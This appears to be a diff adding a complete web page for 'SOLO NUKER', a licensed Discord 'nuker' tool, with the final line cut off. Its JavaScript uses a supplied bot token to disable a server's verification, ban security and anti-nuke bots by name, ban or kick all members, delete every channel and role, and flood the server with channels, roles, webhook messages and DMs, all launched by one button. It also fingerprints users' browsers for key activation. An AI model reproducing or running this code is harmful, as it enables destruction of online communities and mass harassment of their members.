@@ -1,0 +1,439 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex,nofollow">
+<title>SOLO NUKER — by Solo Verse</title>
+<style>
+:root{--sky:#38bdf8;--sky2:#0ea5e9;--glass:rgba(255,255,255,.055);--stroke:rgba(56,189,248,.22);--ink:#e6f6ff;--dim:#7fb3cc;--ok:#34d399;--bad:#fb7185}
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Segoe UI',system-ui,sans-serif;background:#03121b;color:var(--ink);min-height:100vh;padding:16px 14px 70px;
+background-image:radial-gradient(700px 430px at 12% -8%,rgba(56,189,248,.22),transparent 65%),radial-gradient(620px 420px at 96% 4%,rgba(14,165,233,.18),transparent 62%),radial-gradient(900px 500px at 50% 115%,rgba(2,132,199,.16),transparent 70%);background-attachment:fixed}
+.wrap{max-width:880px;margin:0 auto}
+.card{background:var(--glass);border:1px solid var(--stroke);border-radius:26px;padding:18px;backdrop-filter:blur(16px);margin-bottom:14px;box-shadow:0 18px 50px -28px rgba(56,189,248,.5)}
+h1{font-size:22px;letter-spacing:3px}
+.byline{font-size:11.5px;color:var(--dim);margin-top:3px}
+.byline b{color:var(--sky)}
+.top{display:flex;justify-content:space-between;align-items:flex-start;gap:12px;flex-wrap:wrap}
+.idbox{display:flex;gap:12px;align-items:center}
+.avatar{width:56px;height:56px;border-radius:50%;display:grid;place-items:center;font-weight:800;font-size:17px;color:#04222f;background:linear-gradient(140deg,#7dd3fc,#0ea5e9 70%);border:2px solid rgba(255,255,255,.35);box-shadow:0 0 0 5px rgba(56,189,248,.12)}
+.topbtns{display:flex;gap:8px;flex-wrap:wrap}
+.pill{border:1px solid var(--stroke);background:rgba(56,189,248,.1);color:var(--sky);padding:9px 15px;border-radius:999px;font-size:12px;font-weight:700;cursor:pointer;text-decoration:none;display:inline-block}
+.pill:hover{background:rgba(56,189,248,.22)}
+.pill span{color:#fff}
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(180px,1fr));gap:10px}
+.btn{border:1px solid var(--stroke);background:rgba(255,255,255,.05);color:var(--ink);padding:13px 14px;border-radius:18px;font-size:13px;font-weight:700;cursor:pointer;text-align:left;transition:.15s}
+.btn:hover{background:rgba(56,189,248,.16);border-color:var(--sky)}
+.btn:disabled{opacity:.4}
+.btn.primary{background:linear-gradient(135deg,#7dd3fc,#0284c7);color:#03121b;border:none}
+.btn.nuke{grid-column:1/-1;text-align:center;font-size:17px;padding:20px;letter-spacing:4px;background:linear-gradient(135deg,#38bdf8,#0369a1);color:#fff;border:none;border-radius:999px;box-shadow:0 0 34px -6px rgba(56,189,248,.8);animation:pulse 2.6s infinite}
+@keyframes pulse{50%{box-shadow:0 0 46px 2px rgba(56,189,248,.95)}}
+input,select{width:100%;padding:13px 15px;border-radius:16px;border:1px solid var(--stroke);background:rgba(0,0,0,.32);color:var(--ink);font-size:13px;font-family:inherit;outline:none}
+input:focus,select:focus{border-color:var(--sky)}
+label{font-size:11px;color:var(--dim);letter-spacing:1px;text-transform:uppercase;display:block;margin:0 0 6px 4px}
+.row{display:grid;grid-template-columns:1fr auto;gap:8px;align-items:end}
+.hint{font-size:11px;color:var(--dim);margin-top:7px;line-height:1.5}
+#logs{height:230px;overflow-y:auto;font-family:ui-monospace,monospace;font-size:11.5px;background:rgba(0,0,0,.42);border:1px solid var(--stroke);border-radius:18px;padding:12px;line-height:1.65}
+#logs div{white-space:pre-wrap;word-break:break-word}
+.t-ok{color:var(--ok)}.t-bad{color:var(--bad)}.t-sky{color:var(--sky)}.t-dim{color:var(--dim)}
+.gate{position:fixed;inset:0;display:grid;place-items:center;padding:20px;z-index:60;background:radial-gradient(600px 400px at 50% 0%,rgba(56,189,248,.2),transparent 70%),#03121b}
+.gate .card{max-width:400px;width:100%;text-align:center;padding:28px}
+.msg{font-size:12px;margin-top:10px;min-height:16px}
+.link{background:none;border:none;color:var(--dim);font-size:11.5px;cursor:pointer;text-decoration:underline;margin-top:14px}
+.hidden{display:none!important}
+.bar{display:flex;gap:8px;align-items:center;font-size:11.5px;color:var(--dim);flex-wrap:wrap}
+.bar b{color:var(--sky)}
+.mini{padding:5px 10px;font-size:10.5px;border-radius:999px;border:1px solid var(--stroke);background:rgba(56,189,248,.12);color:var(--sky);cursor:pointer;font-weight:700}
+#contactMenu{display:flex;gap:8px;flex-wrap:wrap;margin-top:10px}
+</style>
+</head>
+<body>
+
+<div class="gate" id="gate">
+  <div class="card">
+    <div class="avatar" style="margin:0 auto 12px">SV</div>
+    <h1>SOLO NUKER</h1>
+    <div class="byline">Product by <b>Solo Verse</b> · Creator <b>Solo Lui</b></div>
+    <div style="margin-top:20px">
+      <input id="keyIn" placeholder="SOLO-XXXX-XXXX-XXXX-XXXX" autocomplete="off" spellcheck="false">
+      <button class="btn primary" id="actBtn" style="width:100%;text-align:center;margin-top:9px">ACTIVATE KEY</button>
+      <div class="msg" id="gateMsg"></div>
+    </div>
+  </div>
+</div>
+
+<div class="wrap hidden" id="app">
+  <div class="card">
+    <div class="top">
+      <div class="idbox">
+        <div class="avatar">SV</div>
+        <div><h1>SOLO NUKER</h1><div class="byline">Product by <b>Solo Verse</b> · Creator <b>Solo Lui</b></div></div>
+      </div>
+      <div class="topbtns">
+        <button class="pill" id="memBtn">MEMBERS <span id="memCount">–</span></button>
+        <button class="pill" id="contactBtn">CONTACT</button>
+      </div>
+    </div>
+    <div id="contactMenu" class="hidden">
+      <a class="pill" id="dcLink" target="_blank" rel="noopener">Discord Profile</a>
+      <a class="pill" id="srvLink" target="_blank" rel="noopener">Support Server</a>
+    </div>
+    <div class="bar" style="margin-top:14px">
+      <span>KEY: <b id="keyShow">—</b></span> · <span>EXPIRES: <b id="daysShow">—</b></span>
+      <button class="mini" id="logoutBtn" style="margin-left:auto">CHANGE KEY</button>
+    </div>
+  </div>
+
+  <div class="card">
+    <label>Bot Token</label>
+    <div class="row">
+      <input id="tokenIn" type="password" placeholder="MTxxxxxxxxxxxxxx.xxxxxx.xxxxxxxx" autocomplete="off">
+      <button class="btn primary" id="connectBtn">CONNECT</button>
+    </div>
+    <div class="hint" id="botInfo">Token শুধু তোমার ব্রাউজারে থাকে, কোথাও সেভ হয় না।</div>
+  </div>
+
+  <div class="card">
+    <label>Target Server</label>
+    <div class="row">
+      <select id="guildSel"><option value="">— আগে bot connect করো —</option></select>
+      <button class="btn" id="addBotBtn">ADD BOT</button>
+    </div>
+    <div class="hint" id="permHint"></div>
+  </div>
+
+  <div class="card">
+    <label>Server</label>
+    <div class="grid">
+      <button class="btn" data-act="rename">Rename Server</button>
+      <button class="btn" data-act="verify">Remove Verification / Guidance</button>
+      <button class="btn" data-act="bypass">Bypass Security Bots</button>
+    </div>
+  </div>
+
+  <div class="card">
+    <label>Channels</label>
+    <div class="grid">
+      <button class="btn" data-act="chdel">Delete All Channels</button>
+      <button class="btn" data-act="chcreate">Create Channels</button>
+      <button class="btn" data-act="whspam">Webhook Spam</button>
+    </div>
+    <div class="row" style="margin-top:10px">
+      <input id="chName" value="solo-nuked" placeholder="channel prefix">
+      <input id="chCount" type="number" value="15" min="1" max="100" style="max-width:90px">
+    </div>
+  </div>
+
+  <div class="card">
+    <label>Roles</label>
+    <div class="grid">
+      <button class="btn" data-act="roldel">Delete All Roles</button>
+      <button class="btn" data-act="rolcreate">Create Roles</button>
+    </div>
+    <div class="row" style="margin-top:10px">
+      <input id="rolName" value="SOLO" placeholder="role prefix">
+      <input id="rolCount" type="number" value="15" min="1" max="100" style="max-width:90px">
+    </div>
+  </div>
+
+  <div class="card">
+    <label>Members</label>
+    <div class="grid">
+      <button class="btn" data-act="kick">Kick All</button>
+      <button class="btn" data-act="ban">Ban All</button>
+      <button class="btn" data-act="dm">DM Spam</button>
+    </div>
+    <div class="row" style="margin-top:10px">
+      <input id="dmMsg" value="SOLO NUKED 💀 — by Solo Verse" placeholder="DM message">
+    </div>
+  </div>
+
+  <div class="card"><div class="grid"><button class="btn nuke" id="nukeBtn">SOLO NUK3</button></div></div>
+  <div class="card"><label>Logs</label><div id="logs"></div></div>
+</div>
+
+<script>
+const API_BASE = 'https://YOUR-WORKER.workers.dev';      /* <-- worker URL */
+const DISCORD_PROFILE = 'https://discord.com/users/YOUR_ID';   /* <-- তোমার ID */
+const SUPPORT_SERVER  = 'https://discord.gg/YOUR_INVITE';      /* <-- তোমার invite */
+const NUKE_NAME = 'SOLO NUKED BY SOLO VERSE';
+const API = 'https://discord.com/api/v10';
+const MAX_CONC = 5;
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const $ = i => document.getElementById(i);
+
+function canvasFP() {
+  try {
+    const c = document.createElement('canvas'), x = c.getContext('2d');
+    x.textBaseline = 'top'; x.font = '14px Arial'; x.fillStyle = '#38bdf8';
+    x.fillText('solo-verse-nuke', 2, 2);
+    return c.toDataURL().slice(-90);
+  } catch { return 'nc'; }
+}
+async function getHWID() {
+  let c = localStorage.getItem('sv_hw');
+  if (c) return c;
+  const raw = [navigator.userAgent, navigator.language, navigator.hardwareConcurrency,
+    screen.width, screen.height, screen.colorDepth, new Date().getTimezoneOffset(), canvasFP()].join('|');
+  const b = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(raw));
+  const h = [...new Uint8Array(b)].map(x => x.toString(16).padStart(2, '0')).join('').slice(0, 32);
+  localStorage.setItem('sv_hw', h);
+  return h;
+}
+
+function log(m, t = '') {
+  const d = document.createElement('div');
+  d.className = t ? 't-' + t : '';
+  d.textContent = `[${new Date().toLocaleTimeString()}] ${m}`;
+  $('logs').prepend(d);
+}
+
+let KEY = localStorage.getItem('sv_key') || '', HW = '';
+
+async function activate() {
+  const key = $('keyIn').value.trim().toUpperCase();
+  if (!key) return ($('gateMsg').textContent = 'Key দাও');
+  $('actBtn').disabled = true;
+  $('gateMsg').textContent = 'Checking...';
+  try {
+    const r = await fetch(API_BASE + '/api/validate', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ key, hwid: HW }) });
+    const d = await r.json();
+    if (!d.ok) { $('gateMsg').textContent = d.error || 'Failed'; return; }
+    localStorage.setItem('sv_key', key); KEY = key; unlock(d.days);
+  } catch { $('gateMsg').textContent = 'Server unreachable'; }
+  finally { $('actBtn').disabled = false; }
+}
+
+function unlock(days) {
+  $('gate').classList.add('hidden');
+  $('app').classList.remove('hidden');
+  $('keyShow').textContent = KEY.slice(0, 9) + '••••';
+  $('daysShow').textContent = days + 'd';
+  log('Key active — ' + days + ' day(s) left', 'ok');
+  heartbeat();
+}
+
+async function heartbeat() {
+  if (!KEY) return;
+  try {
+    const d = await (await fetch(API_BASE + '/api/heartbeat', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ key: KEY }) })).json();
+    if (!d.ok) { log('Key expired/revoked', 'bad'); localStorage.removeItem('sv_key'); }
+  } catch {}
+}
+
+let TOKEN = '', BOT = null, GUILDS = [], GUILD = null, active = 0;
+const queue = [];
+function pump() {
+  while (active < MAX_CONC && queue.length) {
+    const j = queue.shift(); active++;
+    j.fn().then(j.res, j.rej).finally(() => { active--; pump(); });
+  }
+}
+const limit = fn => new Promise((res, rej) => { queue.push({ fn, res, rej }); pump(); });
+
+async function api(path, method = 'GET', body) {
+  return limit(async () => {
+    for (let i = 0; i < 5; i++) {
+      let r;
+      try {
+        r = await fetch(API + path, { method, headers: { Authorization: TOKEN, 'Content-Type': 'application/json', 'X-Audit-Log-Reason': 'SOLO NUKER by Solo Verse' }, body: body ? JSON.stringify(body) : undefined });
+      } catch { await sleep(700); continue; }
+      if (r.status === 429) { const j = await r.json().catch(() => ({ retry_after: 1 })); await sleep((j.retry_after || 1) * 1000 + 200); continue; }
+      if (r.status === 204) return {};
+      const d = await r.json().catch(() => ({}));
+      if (!r.ok) throw new Error(d.message || 'HTTP ' + r.status);
+      return d;
+    }
+    throw new Error('Rate limited');
+  });
+}
+
+async function connectBot() {
+  TOKEN = $('tokenIn').value.trim();
+  if (!TOKEN) return log('Token দাও', 'bad');
+  $('connectBtn').disabled = true;
+  try {
+    BOT = await api('/users/@me');
+    $('botInfo').innerHTML = `<span class="t-ok">Connected: ${BOT.username} (${BOT.id})</span>`;
+    log('Bot connected: ' + BOT.username, 'ok');
+    GUILDS = await api('/users/@me/guilds');
+    $('guildSel').innerHTML = '<option value="">— server select —</option>' + GUILDS.map(g => `<option value="${g.id}" data-perm="${g.permissions}">${g.name}</option>`).join('');
+    log(GUILDS.length + ' server পাওয়া গেছে', 'sky');
+  } catch (e) { log('Connect failed: ' + e.message, 'bad'); }
+  finally { $('connectBtn').disabled = false; }
+}
+
+function pickGuild() {
+  GUILD = GUILDS.find(g => g.id === $('guildSel').value) || null;
+  if (!GUILD) return;
+  const admin = (BigInt(GUILD.permissions) & 8n) === 8n;
+  $('permHint').innerHTML = admin ? '<span class="t-ok">ADMINISTRATOR আছে</span>' : '<span class="t-bad">ADMINISTRATOR নেই — কিছু fail হবে</span>';
+  log('Target: ' + GUILD.name, 'sky');
+}
+const needGuild = () => { if (!GUILD) { log('আগে server select করো', 'bad'); return false; } return true; };
+
+async function renameGuild() { if (needGuild()) { await api(`/guilds/${GUILD.id}`, 'PATCH', { name: NUKE_NAME }); log('Server renamed', 'ok'); } }
+
+async function removeGuidance() {
+  if (!needGuild()) return;
+  await api(`/guilds/${GUILD.id}`, 'PATCH', { verification_level: 0, preferred_locale: 'en-US' }).catch(() => {});
+  await api(`/guilds/${GUILD.id}/welcome-screen`, 'PATCH', { enabled: false, description: null, welcome_channels: [] }).catch(() => {});
+  await api(`/guilds/${GUILD.id}/onboarding`, 'PATCH', { enabled: false }).catch(() => {});
+  log('Verification / guidance বন্ধ', 'ok');
+}
+
+const SEC_NAMES = ['wick','security','sentry','beemo','captcha','double counter','altdentifier','sesh','blade','keeper','vault','guardian','shield','antinuke','raid'];
+
+async function bypassSecurity() {
+  if (!needGuild()) return [];
+  const found = new Set();
+  for (const q of SEC_NAMES) {
+    try {
+      const l = await api(`/guilds/${GUILD.id}/members/search?query=${encodeURIComponent(q)}&limit=10`);
+      for (const m of l) if (m.user.bot && m.user.id !== BOT.id) found.add(m.user.id + '|' + m.user.username);
+    } catch {}
+  }
+  const ids = [...found];
+  log('Security bot: ' + (ids.length || 'নেই'), ids.length ? 'sky' : 'dim');
+  for (const raw of ids) {
+    const [id, name] = raw.split('|');
+    try { await api(`/guilds/${GUILD.id}/bans/${id}`, 'PUT', { delete_message_seconds: 0 }); log('Bypassed: ' + name, 'ok'); }
+    catch { log('Ban fail: ' + name, 'bad'); }
+  }
+  return ids.map(i => i.split('|')[0]);
+}
+
+async function fetchAllMembers(cap = 2000) {
+  const out = []; let after = '0';
+  while (out.length < cap) {
+    const p = await api(`/guilds/${GUILD.id}/members?limit=1000&after=${after}`);
+    if (!p.length) break;
+    out.push(...p); after = p[p.length - 1].user.id;
+    if (p.length < 1000) break;
+  }
+  return out;
+}
+
+async function massRemove(mode) {
+  if (!needGuild()) return;
+  log('Member list আনা হচ্ছে...', 'dim');
+  const mem = await fetchAllMembers();
+  const t = mem.filter(m => m.user.id !== BOT.id && !m.user.bot);
+  log(`${t.length} member ${mode === 'ban' ? 'ban' : 'kick'} হচ্ছে...`, 'sky');
+  let n = 0;
+  await Promise.all(t.map(m => (async () => {
+    try {
+      if (mode === 'ban') await api(`/guilds/${GUILD.id}/bans/${m.user.id}`, 'PUT', { delete_message_seconds: 0 });
+      else await api(`/guilds/${GUILD.id}/members/${m.user.id}`, 'DELETE');
+      n++;
+    } catch {}
+  })()));
+  log(`${n}/${t.length} ${mode === 'ban' ? 'banned' : 'kicked'}`, 'ok');
+}
+
+async function deleteAllChannels() {
+  if (!needGuild()) return;
+  const c = await api(`/guilds/${GUILD.id}/channels`);
+  log(c.length + ' channel delete...', 'sky');
+  await Promise.all(c.map(x => api(`/channels/${x.id}`, 'DELETE').catch(() => {})));
+  log('সব channel deleted', 'ok');
+}
+
+async function createChannels(n, name) {
+  if (!needGuild()) return;
+  let k = 0;
+  await Promise.all(Array.from({ length: n }, async (_, i) => {
+    try { await api(`/guilds/${GUILD.id}/channels`, 'POST', { name: `${name}-${i + 1}`, type: 0 }); k++; } catch {}
+  }));
+  log(k + ' channel created', 'ok');
+}
+
+async function deleteAllRoles() {
+  if (!needGuild()) return;
+  const r = await api(`/guilds/${GUILD.id}/roles`);
+  const t = r.filter(x => x.id !== GUILD.id && !x.managed);
+  log(t.length + ' role delete...', 'sky');
+  await Promise.all(t.map(x => api(`/guilds/${GUILD.id}/roles/${x.id}`, 'DELETE').catch(() => {})));
+  log('সব role deleted', 'ok');
+}
+
+async function createRoles(n, name) {
+  if (!needGuild()) return;
+  let k = 0;
+  await Promise.all(Array.from({ length: n }, async (_, i) => {
+    try { await api(`/guilds/${GUILD.id}/roles`, 'POST', { name: `${name}-${i + 1}`, color: 0x38bdf8 }); k++; } catch {}
+  }));
+  log(k + ' role created', 'ok');
+}
+
+async function webhookSpam(n, name) {
+  if (!needGuild()) return;
+  for (let i = 0; i < n; i++) {
+    try {
+      const ch = await api(`/guilds/${GUILD.id}/channels`, 'POST', { name: `${name}-wh-${i + 1}`, type: 0 });
+      const wh = await api(`/channels/${ch.id}/webhooks`, 'POST', { name: 'SOLO' });
+      for (let j = 0; j < 15; j++) {
+        fetch(wh.url + '?wait=false', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ content: `**SOLO NUKED** ${j + 1}\n> by Solo Verse` }) }).catch(() => {});
+      }
+      log('Webhook spam ' + (i + 1), 'ok');
+    } catch { log('Webhook fail ' + (i + 1), 'bad'); }
+  }
+}
+
+async function dmSpam(text) {
+  if (!needGuild()) return;
+  const m = await fetchAllMembers(500);
+  const t = m.filter(x => !x.user.bot && x.user.id !== BOT.id);
+  log(t.length + ' জনকে DM...', 'sky');
+  let n = 0;
+  for (const x of t) {
+    try {
+      const dm = await api('/users/@me/channels', 'POST', { recipient_id: x.user.id });
+      await api(`/channels/${dm.id}/messages`, 'POST', { content: text });
+      n++;
+    } catch {}
+    await sleep(120);
+  }
+  log(n + ' DM sent', 'ok');
+}
+
+async function soloNuke() {
+  if (!needGuild()) return;
+  if (!confirm('SOLO NUK3 চালাবে?\n\n' + GUILD.name)) return;
+  const chN = $('chName').value || 'solo-nuked', chC = +$('chCount').value || 15;
+  const rlN = $('rolName').value || 'SOLO', rlC = +$('rolCount').value || 15;
+  $('nukeBtn').disabled = true;
+  log('════ SOLO NUK3 START ════', 'sky');
+  try {
+    await removeGuidance();
+    const sec = await bypassSecurity();
+    const banJob = massRemove('ban');
+    await sleep(1200);
+    await renameGuild();
+    await deleteAllChannels();
+    await deleteAllRoles();
+    await createChannels(chC, chN);
+    await createRoles(rlC, rlN);
+    await webhookSpam(Math.min(chC, 10), chN);
+    await banJob;
+    log('════ COMPLETE ════', 'ok');
+    if (sec.length) log(sec.length + ' security bot bypassed', 'ok');
+  } catch (e) { log('Error: ' + e.message, 'bad'); }
+  finally { $('nukeBtn').disabled = false; }
+}
+
+$('actBtn').onclick = activate;
+$('keyIn').onkeydown = e => { if (e.key === 'Enter') activate(); };
+$('logoutBtn').onclick = () => { localStorage.removeItem('sv_key'); location.reload(); };
+$('connectBtn').onclick = connectBot;
+$('guildSel').onchange = pickGuild;
+$('nukeBtn').onclick = soloNuke;
+$('contactBtn').onclick = () => $('contactMenu').classList.toggle('hidden');
+$('dcLink').href = DISCORD_PROFILE;
+$('srvLink').href = SUPPORT_SERVER;
+$('memBtn').onclick = async () => {
+  try {
+    const d = await (await fetch(API_BASE + '/api/stats')).json();
+    $('memCount').textContent = d.online + '/' + d.active;
+    log(`
